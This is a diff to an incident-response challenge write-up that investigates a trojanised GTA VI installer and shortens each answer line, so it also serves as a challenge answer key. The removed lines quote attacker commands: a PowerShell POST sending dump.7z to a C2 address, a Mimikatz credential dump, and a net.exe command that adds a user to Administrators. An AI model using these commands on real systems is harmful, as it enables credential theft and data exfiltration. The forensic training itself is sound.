@@ -1,4 +1,3 @@
-
 <div align="center">
 <h1>Beta Gamer - Endpoint Forensics</h1>
 </div>
@@ -40,7 +39,7 @@ Opening `global-messages-db.sqlite` in **DB Browser for SQLite** (`messagesText_
   <img src="./Images/1.3.png" alt="DB Browser showing attacker email address and subject line" width="100%"/>
 </div>
 
-> Answer: Mozilla Thunderbird; gamerhelp@mail2tor.com; Download GTA VI Beta Not Working
+> Answer: gamerhelp@mail2tor.com
 
 <br>
 
@@ -68,7 +67,7 @@ Inspecting **Google Chrome**'s `History` database (`downloads` table) showed `C:
   <img src="./Images/2.2.png" alt="Chrome History downloads table showing source URL" width="100%"/>
 </div>
 
-> Answer: GTAVI_Installer_x64 (1).exe, https://0xguts.github.io/
+> Answer: https://0xguts.github.io/GTAVI_Installer_x64.exe
 
 <br>
 
@@ -102,7 +101,7 @@ Running `strings.exe` on `GTAVI_Installer_x64 (1).exe` showed `PAYLOAD:` and `ws
   <img src="./Images/3.3.png" alt="strings.exe and certutil SHA-256 output for the malicious installer" width="100%"/>
 </div>
 
-> Answer: ffa8ece7d60d5dde43d7bfc5d90bae9fd5ae28e67ebd1c7b7152b317da243e84; winPEASx64.exe, SharPersist.exe, UpdateCheck.exe
+> Answer: C:\Users\neo-gamer\AppData\GTAVI_Game_Temp
 
 <br>
 
@@ -124,7 +123,7 @@ The binary was executed, and upon execution, it established a connection. <b>Cou
   <img src="./Images/4.png" alt="Sysmon Event ID 3 JSON payload showing C2 IP, port, and UTC timestamp" width="100%"/>
 </div>
 
-> Answer: 2024-12-12 15:30:39, 3.147.237.39:3388
+> Answer: 3.147.237.39:3388
 
 <br>
 
@@ -158,7 +157,7 @@ As documented in **SharPersist**'s reference table, switches `-t schtask`, `-t r
   <img src="./Images/5.3.png" alt="SharPersist persistence techniques documentation" width="100%"/>
 </div>
 
-> Answer: SharPersist.exe (Scheduled Task, Registry, Startup Folder)
+> Answer: SharPersist.exe
 
 <br>
 
@@ -180,7 +179,7 @@ Checking `Security.evtx` (**Event ID `4720`**, `account was created`) revealed t
   <img src="./Images/6.png" alt="Security Event ID 4720 showing creation of disguised backdoor account" width="100%"/>
 </div>
 
-> Answer: EC2AMAZ-KJUI6D1\MS-Defender-Admin (created by EC2AMAZ-KJUI6D1\dev)
+> Answer: MS-Defender-Admin
 
 <br>
 
@@ -202,7 +201,7 @@ The attacker altered a script to add the current user to the Administrator group
   <img src="./Images/7.png" alt="Sysmon ProcessCreate showing PowerShell script adding user to Administrators" width="100%"/>
 </div>
 
-> Answer: C:\Users\neo-gamer\Documents\Dir_hash.ps1; net.exe localgroup Administrators neo-gamer /add
+> Answer: C:\Users\neo-gamer\Documents\Dir_hash.ps1
 
 <br>
 
@@ -224,7 +223,7 @@ Credential dumping activity was detected by Microsoft Defender. The attacker exe
   <img src="./Images/8.png" alt="Windows Defender log showing Mimikatz detection on notkatz.exe" width="100%"/>
 </div>
 
-> Answer: C:\Users\neo-gamer\AppData\GTAVI_Game_Temp\notkatz.exe privilege::debug sekurlsa::logonpasswords exit; HackTool:Win32/Mimikatz.I
+> Answer: 2024-12-13 15:06:55
 
 <br>
 
@@ -246,7 +245,7 @@ Filtering the **Windows Defender** Operational log (`wd.csv`) for **Event ID `50
   <img src="./Images/9.png" alt="Windows Defender Event ID 5001 showing protection disabled" width="100%"/>
 </div>
 
-> Answer: 2024-12-13 16:05:47, Event ID 5001
+> Answer: 2024-12-13 16:05:47
 
 <br>
 
@@ -268,7 +267,7 @@ Checking `Security.evtx` (**Event ID `4624`**, `Successful logon`) showed `EC2AM
   <img src="./Images/10.png" alt="Security Event ID 4624 showing remote logon to MS-Defender-Admin" width="100%"/>
 </div>
 
-> Answer: DESKTOP-1HTKTGB (18.116.26.22)
+> Answer: 18.116.26.227
 
 <br>
 
@@ -318,7 +317,7 @@ I extracted `C:\Users\MS-Defender-Admin\NTUSER.DAT` using **FTK Imager**...
   <img src="./Images/12.2.png" alt="Registry Explorer showing 7-Zip ArcHistory entries" width="100%"/>
 </div>
 
-> Answer: C:\Users\MS-Defender-Admin\Documents\Defender Temp Files.7z, C:\Users\neo-gamer\AppData\Local\Thunderbird.7z
+> Answer: Thunderbird, Defender Temp Files
 
 <br>
 
@@ -346,7 +345,7 @@ Parsing `$J` and inspecting it in **Timeline Explorer** showed `Defender Temp Fi
   <img src="./Images/13.2.png" alt="Timeline Explorer showing USN Journal rename to dump.7z" width="100%"/>
 </div>
 
-> Answer: C:\$Extend\$UsnJrnl\$J, dump.7z
+> Answer: dump.7z
 
 <br>
 
@@ -368,4 +367,4 @@ Checking `C:\Users\MS-Defender-Admin\AppData\Roaming\Microsoft\Windows\PowerShel
   <img src="./Images/14.png" alt="ConsoleHost_history.txt showing PowerShell POST exfiltration to C2" width="100%"/>
 </div>
 
-> Answer: Invoke-WebRequest -Uri 3.147.237.39:8888 -Method POST -InFile "dump.7z" -usebasicparsing; 3.147.237.39:8888
+> Answer: 3.147.237.39:8888
